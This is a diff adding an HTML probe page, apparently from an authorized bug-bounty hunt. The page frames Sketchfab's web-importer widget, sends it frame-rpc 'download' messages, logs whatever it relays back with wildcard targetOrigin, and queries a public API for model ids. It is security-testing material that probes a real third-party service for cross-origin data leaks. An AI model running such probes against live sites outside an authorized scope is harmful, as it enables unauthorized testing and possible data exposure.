@@ -1,0 +1,38 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>i7738 web-importer frame-rpc probe</title></head>
+<body>
+<h3>Buggy hunt-32 intent 7738 — authorized test of apps.sketchfab.com/web-importer frame-rpc</h3>
+<p>This page frames the Sketchfab web-importer widget and sends it frame-rpc "download" calls
+to see what the widget does with the uid argument and what it relays back with targetOrigin "*".</p>
+<div id="log" style="font:12px monospace;white-space:pre-wrap"></div>
+<iframe id="f" src="https://apps.sketchfab.com/web-importer/index.html" style="width:800px;height:500px;border:1px solid #333"></iframe>
+<script>
+window.__res = [];
+function log(s){ window.__res.push(s); document.getElementById('log').textContent += s + "\n"; }
+window.addEventListener('message', function(e){
+  var d;
+  try { d = JSON.stringify(e.data); } catch(err){ d = String(e.data); }
+  if (d && d.length > 1200) d = d.slice(0,1200) + '...[truncated]';
+  log('<= from ' + e.origin + ': ' + d);
+});
+var seq = 0;
+window.rpc = function(method, args){
+  var w = document.getElementById('f').contentWindow;
+  var msg = {protocol:'frame-rpc', version:'1.0.0', sequence:seq++, method:method, arguments:args};
+  w.postMessage(msg, '*');
+  log('=> sent method=' + method + ' args=' + JSON.stringify(args));
+};
+window.probe = async function(){
+  // find a real downloadable public model uid, using the permissive CORS on api.sketchfab.com
+  try {
+    var r = await fetch('https://api.sketchfab.com/v3/search?type=models&q=cube&downloadable=true&count=3');
+    var j = await r.json();
+    window.__uids = (j.results||[]).map(function(m){ return m.uid; });
+    log('uids: ' + JSON.stringify(window.__uids));
+  } catch(err){ log('search failed: ' + err); }
+};
+</script>
+</body>
+</html>
